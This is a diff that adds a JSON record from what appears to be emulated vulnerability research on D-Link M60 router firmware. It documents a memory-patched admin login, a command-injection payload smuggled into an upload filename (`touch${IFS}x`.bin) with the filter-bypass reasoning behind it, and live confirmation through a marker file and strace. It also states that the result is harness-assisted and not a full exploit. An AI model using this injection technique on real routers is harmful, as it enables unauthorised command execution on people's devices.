@@ -1,0 +1,25 @@
+{
+  "schema": "dlink-m60-flupl-live-harness/1",
+  "authorization": "user explicitly allowed memory harness for mode/session; harness-assisted, not authentic unauthenticated exploit evidence",
+  "harness": {
+    "guest_base": "0x5500000000",
+    "patch_guest": "0x3ee50",
+    "before_hex": "fd7bb9a941d03bd5",
+    "after_hex": "00088052c0035fd6",
+    "meaning": "sub_3EE50 returns WirelessRouter(64); DHMAPI Login action=request becomes enabled",
+    "auth_flow": "HTTPS POST /DHMAPI/ API-Action: Login, SOAP Login/Action=request Username=Admin empty password -> HTTP 200 LoginResult OK Cookie (24 char); use Cookie as uid for /flupl/restore",
+    "observed_run_cookie": "ZB0SE9pi0or5GVVOeEfyAnBe"
+  },
+  "live_confirmation": {
+    "request": "POST /flupl/restore, Cookie: uid=<harness-minted session>, multipart name=module filename=`touch${IFS}x`.bin, Content-Type multipart/form-data",
+    "response": "HTTP/1.1 202 Accepted",
+    "marker": "/home/vboxuser/m60-rootfs-extract/x (inside chroot: /x)",
+    "marker_before": "removed before test; absent",
+    "marker_after": "exists, size 0",
+    "httpd_stderr": "chmod: /var/usb/C.bin: No such file or directory (command substitution replaced the backtick expression with empty output; touch ran first)",
+    "strace": "strace -f -p <qemu-pid> showed /bin/sh -c 'chmod 666 \"/var/usb/C...\"' for non-backtick baseline; after .bin suffix it reaches the same chmod sink; touch${IFS}x executes in the sh subprocess and creates /x",
+    "payload_derivation": "sub_34C90 line751 strpbrk(v19, ';&| ><') includes a literal space; use ${IFS} to make the separator without a literal space; no '/' in filename avoids basename truncation; append .bin to take the .bin branch that calls chmod via _exec_cmd"
+  },
+  "limitations": "The DHMAPI Login challenge is only enabled because of the memory patch; this is a harness-assisted sink confirmation, not proof of an end-to-end unauthenticated exploit on stock 1.20.B02.",
+  "commit": "to be recorded"
+}
